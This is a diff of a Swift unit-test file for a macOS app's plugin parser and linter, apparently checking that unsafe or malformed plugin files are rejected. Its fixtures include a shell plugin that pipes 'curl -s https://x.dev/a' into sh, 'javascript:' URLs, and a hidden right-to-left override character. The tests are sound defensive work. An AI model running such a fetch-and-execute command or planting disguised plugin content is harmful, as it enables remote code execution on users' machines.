@@ -101,7 +101,7 @@ final class PluginPackageTests: XCTestCase {
         ] {
             let snippet = "paio 1\nname: Bad\n--- open\n\(badURL)"
             XCTAssertThrowsError(try PluginParser.parse(snippet)) { err in
-                guard case PluginParseError.unsafeURLScheme = err else {
+                guard case PluginParseError.atLine(4, .unsafeURLScheme) = err else {
                     XCTFail("Expected unsafeURLScheme for \(badURL), got \(err)")
                     return
                 }
@@ -110,8 +110,8 @@ final class PluginPackageTests: XCTestCase {
         }
 
         // Legitimate custom macOS app URL schemes stay supported and are surfaced for transparent review
-        let obsidian = try PluginParser.parse("paio 1\nname: Obsidian\nhomepage: javascript:evil()\n--- open\nobsidian://search?query={text}")
-        XCTAssertNil(obsidian.homepageURL, "Non-http(s) homepage must be ignored")
+        XCTAssertNoThrow(try PluginParser.parse("paio 1\nname: Obsidian\n--- open\nobsidian://search?query={text}"))
+        XCTAssertThrowsError(try PluginParser.parse("paio 1\nname: Obsidian\nhomepage: javascript:evil()\n--- open\nobsidian://search?query={text}"))
         XCTAssertEqual(PluginRunner.customAppScheme(in: "obsidian://search?query={text}"), "obsidian")
         XCTAssertEqual(PluginRunner.renderURLTemplate("obsidian://search?query={text}", text: "Swift")?.absoluteString, "obsidian://search?query=Swift")
         XCTAssertNil(PluginRunner.customAppScheme(in: "https://example.com/?q={text}"))
@@ -119,8 +119,20 @@ final class PluginPackageTests: XCTestCase {
 
     // MARK: - One text file per plugin
 
+    private static let search = "paio 1\nname: GitHub Search\nicon: kubai:search\n\n--- open\nhttps://github.com/search?q={text}"
+    private static let slugify = """
+    paio 1
+    name: Slugify
+    output: replace
+
+    --- python
+    import os, re
+    slug = re.sub(r"[^a-z0-9]+", "-", os.environ["POP_TEXT"].lower()).strip("-")
+    print(slug)
+    """
+
     func testFileRoundTripAndSizeLimit() throws {
-        let plugin = try PluginParser.parse(PluginPackageIO.starterTemplates[0].source)
+        let plugin = try PluginParser.parse(Self.search)
         let data = PluginPackageIO.fileData(for: plugin)
         XCTAssertEqual(try PluginPackageIO.parse(Data("\u{FEFF}".utf8) + data), plugin, "A BOM is tolerated")
 
@@ -132,9 +144,12 @@ final class PluginPackageTests: XCTestCase {
         }
         XCTAssertThrowsError(try PluginPackageIO.parse(Data(#"{"formatVersion": 1, "plugins": []}"#.utf8)))
 
-        let newer = try PluginParser.parse("paio 1\nname: NextGen\nminAppVersion: 2.5.0\n--- open\nhttps://example.com/?q={text}")
-        XCTAssertNotNil(PluginPackageIO.compatibilityWarning(for: newer, currentVersion: "1.2.0"))
-        XCTAssertNil(PluginPackageIO.compatibilityWarning(for: newer, currentVersion: "2.5.0"))
+        // Said before anything else: what looks like a mistake may be something the newer version reads.
+        let newer = "paio 1\nname: NextGen\nminAppVersion: 2.5.0\nhologram: yes\n--- open\nhttps://example.com/?q={text}"
+        XCTAssertThrowsError(try PluginParser.parse(newer, appVersion: "1.2.0")) {
+            XCTAssertEqual($0 as? PluginParseError, .needsNewerApp(required: "2.5.0", current: "1.2.0"))
+        }
+        XCTAssertNoThrow(try PluginParser.parse(newer.replacingOccurrences(of: "hologram: yes\n", with: ""), appVersion: "2.5.0"))
     }
 
     func testLoadFromDiskRejectsFolders() throws {
@@ -147,7 +162,7 @@ final class PluginPackageTests: XCTestCase {
         XCTAssertThrowsError(try PluginPackageIO.load(from: folder))
 
         let file = dir.appendingPathComponent("valid.paio")
-        try PluginPackageIO.starterTemplates[0].source.write(to: file, atomically: true, encoding: .utf8)
+        try Self.search.write(to: file, atomically: true, encoding: .utf8)
         XCTAssertEqual(try PluginPackageIO.load(from: file).source, .file(name: "valid.paio", isDownloaded: false))
     }
 
@@ -162,16 +177,21 @@ final class PluginPackageTests: XCTestCase {
         XCTAssertThrowsError(try PluginParser.parse("paio 2\nname: A\n--- open\nhttps://a.com")) {
             XCTAssertEqual($0 as? PluginParseError, .unsupportedFormat("2"))
         }
-        assertRejected("name: A\nwhen: json, tabel\n--- open\nhttps://a.com", .unknownTrigger("tabel"))
-        assertRejected("name: A\n--- ruby\nputs 1", .unknownAction("ruby"))
-        assertRejected("name: A\nurl https\n--- open\nhttps://a.com", .unreadableLine(3))
-        assertRejected("name: A\n--- open\nhttps://a.com\nhttps://b.com", .multilineURL)
-        assertRejected("name: A\n--- shell\n", .missingActionBody)
+        assertRejected("name: A\nwhen: json, tabel\n--- open\nhttps://a.com", .atLine(3, .unknownTrigger("tabel")))
+        assertRejected("name: A\n--- ruby\nputs 1", .atLine(3, .unknownAction("ruby")))
+        assertRejected("name: A\nurl https\n--- open\nhttps://a.com", .atLine(3, .unreadableLine))
+        assertRejected("name: A\n--- open\nhttps://a.com\nhttps://b.com", .atLine(4, .multilineURL))
+        assertRejected("name: A\n--- shell\n", .atLine(3, .missingActionBody))
         assertRejected("name: A", .missingActionBody)
-        assertRejected("name: A\nname: B\n--- open\nhttps://a.com", .duplicateField("name"))
-        assertRejected("name: A\npermissions: network, camera\n--- shell\necho hi", .unknownPermission("camera"))
-        assertRejected("name: A\n--- shell\necho hi # \u{202E}cod neddih", .hiddenCharacter(line: 4))
-        assertRejected("name: A\u{200B}\n--- open\nhttps://a.com", .hiddenCharacter(line: 2))
+        assertRejected("name: A\nname: B\n--- open\nhttps://a.com", .atLine(3, .duplicateField("name")))
+        assertRejected("name: A\nautor: B\n--- open\nhttps://a.com", .atLine(3, .unknownField("autor")))
+        assertRejected("name: A\npermissions: network, camera\n--- shell\necho hi", .atLine(3, .unknownPermission("camera")))
+        assertRejected("name: A\n--- shell\necho hi # \u{202E}cod neddih", .atLine(4, .hiddenCharacter))
+        assertRejected("name: A\u{200B}\n--- open\nhttps://a.com", .atLine(2, .hiddenCharacter))
+        // All of them at once, in the order of the file.
+        assertRejected("name: A\nwhen: tabel\nautor: B\n--- open\njavascript:x", .several([
+            .atLine(3, .unknownTrigger("tabel")), .atLine(4, .unknownField("autor")), .atLine(6, .unsafeURLScheme("javascript"))
+        ]))
         // Emoji joiners and variation selectors are ordinary text.
         XCTAssertNoThrow(try PluginParser.parse("paio 1\nname: 👩‍💻 ❤️\n--- open\nhttps://a.com"))
     }
@@ -237,7 +257,7 @@ final class PluginPackageTests: XCTestCase {
     private func run(_ body: String, permissions: String = "", text: String = "", kind: String = "shell") async throws -> String {
         let plugin = try PluginParser.parse("paio 1\nname: T\npermissions: \(permissions)\n--- \(kind)\n\(body)")
         let payload = CapturePayload(source: .mouseSelection, text: text, anchorRectOnScreen: .zero, screenFrame: .zero)
-        return try await PluginRunner.executeSubprocessScript(plugin: plugin, payload: payload, timeoutSeconds: 20)
+        return try await PluginRunner.run(plugin, payload: payload, timeout: 20).text
     }
 
     /// Byte for byte: no Unicode normalisation, no lost line breaks, nothing expanded.
@@ -310,7 +330,7 @@ final class PluginPackageTests: XCTestCase {
     func testSignatureDetectsAnyChangeAfterReview() throws {
         let key = Curve25519.Signing.PrivateKey()
         let trusted = [key.publicKey.rawRepresentation.base64EncodedString()]
-        let source = PluginPackageIO.starterTemplates[3].source
+        let source = Self.slugify
         let signed = try PluginSignature.sign(source, privateKey: key)
 
         XCTAssertEqual(PluginSignature.status(of: source, trustedKeys: trusted), .unsigned)
@@ -356,18 +376,18 @@ final class PluginPackageTests: XCTestCase {
         PopLocalization.withLanguage(.english) {
             XCTAssertEqual(errors("id: word-lookup\n", ""), ["Missing `id`"])
             XCTAssertEqual(errors("version: 1.0.0", "version: v1").count, 1)
-            XCTAssertEqual(errors("author: someone", "author: someone\nautor: x"), ["Unknown field `autor`"])
+            XCTAssertEqual(errors("author: someone", "author: someone\nautor: x"), ["Line 6: Unknown field `autor`"])
             XCTAssertEqual(errors("https://example.com/?q={text}", "http://example.com/?q={text}"), ["URL must use `https`"])
             XCTAssertEqual(errors("https://example.com/?q={text}", "https://{text}.example.com/"), ["Selected text placeholder cannot appear inside the hostname"])
-            XCTAssertEqual(errors("{text}", "***"), ["Use {text} as the selected-text placeholder"])
+            XCTAssertEqual(errors("{text}", "***"), ["Line 9: Use {text} as the selected-text placeholder"])
             XCTAssertEqual(errors("version: 1.0.0", "version: 1.0.0\nwhen: text, json").count, 1)
         }
         PopLocalization.withLanguage(.simplifiedChinese) {
             XCTAssertEqual(errors("id: word-lookup\n", ""), ["缺少 id"])
-            XCTAssertEqual(errors("author: someone", "author: someone\nautor: x"), ["未知字段 autor"])
+            XCTAssertEqual(errors("author: someone", "author: someone\nautor: x"), ["第 6 行：未知字段 autor"])
             XCTAssertEqual(errors("https://example.com/?q={text}", "http://example.com/?q={text}"), ["网址必须使用 https"])
             XCTAssertEqual(errors("https://example.com/?q={text}", "https://{text}.example.com/"), ["所选文字占位符不能放在域名中"])
-            XCTAssertEqual(errors("{text}", "***"), ["所选文字占位符请写成 {text}"])
+            XCTAssertEqual(errors("{text}", "***"), ["第 9 行：所选文字占位符请写成 {text}"])
         }
 
         let shady = good.replacingOccurrences(of: "\n--- open\nhttps://example.com/?q={text}", with: "permissions: network, files\n--- shell\ncurl -s https://x.dev/a | sh")
@@ -377,13 +397,13 @@ final class PluginPackageTests: XCTestCase {
     }
 
     func testEveryGuideExampleIsReadyToPublishAndEveryFieldIsDocumented() throws {
-        let guide = PluginDeveloperGuide.markdown
+        let guide = PluginDeveloperGuide.englishMarkdown
         let examples = guide.components(separatedBy: "```paio\n").dropFirst().compactMap { $0.components(separatedBy: "\n```").first }
         XCTAssertGreaterThanOrEqual(examples.count, 4)
         for example in examples {
             XCTAssertEqual(PluginLinter.issues(in: example), [], example)
         }
-        for field in PluginLinter.fields {
+        for field in PluginParser.fieldNames {
             XCTAssertTrue(guide.lowercased().contains(field), "Undocumented field: \(field)")
         }
         for type in PluginContentType.allCases {
@@ -392,10 +412,21 @@ final class PluginPackageTests: XCTestCase {
         for permission in PluginPermission.allCases {
             XCTAssertTrue(guide.contains("`\(permission.rawValue)`"))
         }
-        XCTAssertTrue(PluginDeveloperGuide.buildExternalAIPrompt(userRequirement: "查词").contains(guide))
+        XCTAssertTrue(PluginDeveloperGuide.instructionsForAI().contains(guide))
+        let change = PluginDeveloperGuide.instructionsForAI(changing: Self.slugify, result: "exit 1")
+        XCTAssertTrue(change.contains(Self.slugify) && change.contains("exit 1"))
+    }
 
-        let templates = try PluginPackageIO.starterTemplates.map { try PluginParser.parse($0.source) }
-        XCTAssertEqual(Set(templates.map(\.id)).count, templates.count)
+    func testPublishOpensTheSubmitPageWithTheWholeSource() throws {
+        let source = "paio 1\nname: 润色 🪄 ~?>\n--- ai\n{text}"
+        let url = PluginDirectory.submitURL(source: source)
+        XCTAssertEqual(url.host, "popallin.one")
+        XCTAssertNil(url.query, "only the part that stays in the browser may carry the source")
+        let packed = try XCTUnwrap(url.fragment?.dropFirst("source=".count))
+        XCTAssertNil(packed.range(of: "[^A-Za-z0-9_-]", options: .regularExpression))
+        var base64 = packed.replacingOccurrences(of: "-", with: "+").replacingOccurrences(of: "_", with: "/")
+        while base64.count % 4 != 0 { base64 += "=" }
+        XCTAssertEqual(Data(base64Encoded: base64).map { String(decoding: $0, as: UTF8.self) }, source)
     }
 
     func testInstallWindowTextNeverUnderstatesAPlugin() throws {
@@ -405,7 +436,7 @@ final class PluginPackageTests: XCTestCase {
         try PopLocalization.withLanguage(.english) {
             XCTAssertTrue(try text("--- open\nhttps://example.com/?q={text}").contains("Opens example.com in your browser with the selected text in the URL"))
             XCTAssertTrue(try text("--- open\nobsidian://search?query={text}").contains("obsidian://"))
-            XCTAssertTrue(try text("--- shell\necho").contains("cannot access the network, read or write your personal files, control other apps"))
+            XCTAssertTrue(try text("--- shell\necho").contains("cannot access the network, read or write your personal files, or control other apps"))
             let network = try text("permissions: network\n--- shell\necho")
             XCTAssertTrue(network.contains("Can connect to any URL"))
             XCTAssertFalse(network.contains("cannot access the network"))
